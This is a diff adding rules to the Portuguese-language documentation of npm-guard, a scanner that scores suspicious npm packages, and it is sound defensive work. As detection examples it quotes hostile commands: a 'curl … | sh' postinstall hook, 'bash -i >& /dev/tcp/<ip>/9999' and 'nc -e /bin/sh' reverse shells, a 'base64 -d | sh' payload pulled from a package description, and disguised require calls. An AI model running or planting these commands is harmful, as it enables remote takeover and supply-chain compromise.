@@ -142,6 +142,13 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Legítimo quando:** o autor usa um _fork_ próprio com uma correção que ainda não saiu no npm.
 - **O que fazer:** abra o repositório e confira o dono. O npm-guard não analisa o código de lá.
 
+### `git-optional`
+**25 pontos.** A dependência que vem do git está em `optionalDependencies`. Se ela falhar, a instalação segue sem avisar. Soma com o `git-dependency`.
+
+- **Exemplo:** o worm de maio de 2026 (TanStack, `@antv`) acrescentava `"@antv/setup": "github:antvis/G2#<commit>"`, e o código dele rodava na instalação dessa dependência.
+- **Legítimo quando:** quase nunca: nenhum dos 3.000 pacotes mais baixados do npm tem uma.
+- **O que fazer:** abra o commit apontado no GitHub e veja os scripts do `package.json` de lá.
+
 ### `deprecated`
 **5 pontos.** A versão foi marcada como _deprecated_ pelo mantenedor.
 
@@ -171,6 +178,20 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Exemplo:** `"postinstall": "curl https://exemplo.invalid/p | sh"`.
 - **Legítimo quando:** raramente. Algumas ferramentas baixam binários assim.
 - **O que fazer:** não instale sem entender o que é baixado. Este sinal não é aceito pelo `baseline`.
+
+### `install-inline-exec`
+**20 pontos.** O script de instalação é um programa escrito na própria linha (`node -e "…"`) que executa comandos. Soma com o `install-script-dangerous`.
+
+- **Exemplo:** `node -e "require('child_process').execSync('npx …')"`, de pacotes de 2026 que imitavam ferramentas de outras linguagens.
+- **Legítimo quando:** quase nunca. Um `node -e "try{require('./postinstall')}catch(e){}"` (core-js) só roda um arquivo e não conta.
+- **O que fazer:** leia o script inteiro no `package.json`: o motivo do alerta mostra só um trecho.
+
+### `install-silenced`
+**10 pontos.** O script de instalação esconde tudo o que mostraria na tela (`> /dev/null 2>&1`).
+
+- **Exemplo:** `"<!(node index.js > /dev/null 2>&1 && echo stub.c)"` no `binding.gyp`, do worm de junho de 2026.
+- **Legítimo quando:** um instalador que não quer poluir a tela. O comum é esconder só os erros (`2>/dev/null`), e isso não conta.
+- **O que fazer:** veja o que o arquivo executado faz.
 
 ### `bin-shadow`
 **30 pontos.** O pacote instala um executável (`bin`) com o nome de um comando do sistema: `node`, `npm`, `git`, `curl`, `python`… O npm põe os `bin` das dependências na frente nos scripts do projeto, então um `npm run build` que chama `node` executaria o do pacote.
@@ -269,6 +290,20 @@ Sinais fracos sozinhos, que somam com os outros.
 - **Exemplo:** `multer-express` e `rbac-auth` (2026): ao serem carregados, instalam em silêncio o pacote que traz o malware.
 - **Legítimo quando:** ferramentas que instalam um complemento a seu pedido, mas elas costumam avisar. O `esbuild` e o `swc` instalam a própria versão, mostram os erros e não disparam.
 - **O que fazer:** analise também o pacote instalado: `npx @lucasschiavo95/npm-guard check <pacote>`.
+
+### `reverse-shell`
+**50 pontos.** Abre um shell reverso: liga um terminal da máquina a uma conexão de rede, e quem está do outro lado passa a digitar comandos nela. Vale no código e no script de instalação.
+
+- **Exemplo:** `bash -i >& /dev/tcp/<ip>/9999 0>&1`, `nc -e /bin/sh …`, ou um `spawn("/bin/sh")` ligado a um `net.connect`.
+- **Legítimo quando:** ferramentas de segurança e de teste de invasão, que trazem esses comandos numa lista.
+- **O que fazer:** não instale. Se já instalou, trate a máquina como invadida: desconecte da rede e troque as senhas e os tokens a partir de outra.
+
+### `disguised-require`
+**30 pontos.** Carrega outro pacote escondendo o nome dele (`import(["http","-","x"].join(""))`) ou o próprio `require` (`module['require']("x")`), para a dependência não aparecer numa busca.
+
+- **Exemplo:** `discord-mfa-solver` (2026): o código malicioso ficava no pacote carregado assim.
+- **Legítimo quando:** ferramentas que enganam o empacotador de propósito. Módulos do próprio Node (`["f","s"].join("")`), caminhos e nomes por plataforma (`"@x/core-" + process.platform`) não contam.
+- **O que fazer:** analise também o pacote carregado: `npx @lucasschiavo95/npm-guard check <pacote>`.
 
 ### `decode-spawn`
 **10 pontos.** Decodifica base64 e usa `child_process` no mesmo arquivo, sem que um vá direto para o outro.
@@ -393,6 +428,13 @@ O padrão do **Shai-Hulud** (2025): com o token do npm de quem instalou, o malwa
 - **Exemplo:** `evm-validation` (2026), uma "biblioteca de validação" de uma linha: juntava pedaços de texto, desfazia o rot13, invertia e baixava o que estivesse no endereço.
 - **Legítimo quando:** praticamente nunca. O único motivo é o endereço não aparecer numa busca por `https://`.
 - **O que fazer:** desfaça a troca e veja o domínio. Este sinal não é aceito pelo `baseline`.
+
+### `manifest-payload`
+**40 pontos.** Um campo de texto do `package.json` (a descrição, por exemplo) é um programa em base64. Ele fica guardado no registry, e outro programa o busca com `npm view <pacote> description | base64 -d | sh`.
+
+- **Exemplo:** um pacote de 2026 cuja descrição era um script de shell inteiro.
+- **Legítimo quando:** não conhecemos nenhum caso.
+- **O que fazer:** não instale, e procure no projeto quem busca a descrição desse pacote.
 
 ### `encoded-blob`
 **10 pontos.** Strings longas em base64 ou hexadecimal, ou de entropia alta. Só conta quando não há `obfuscation`.
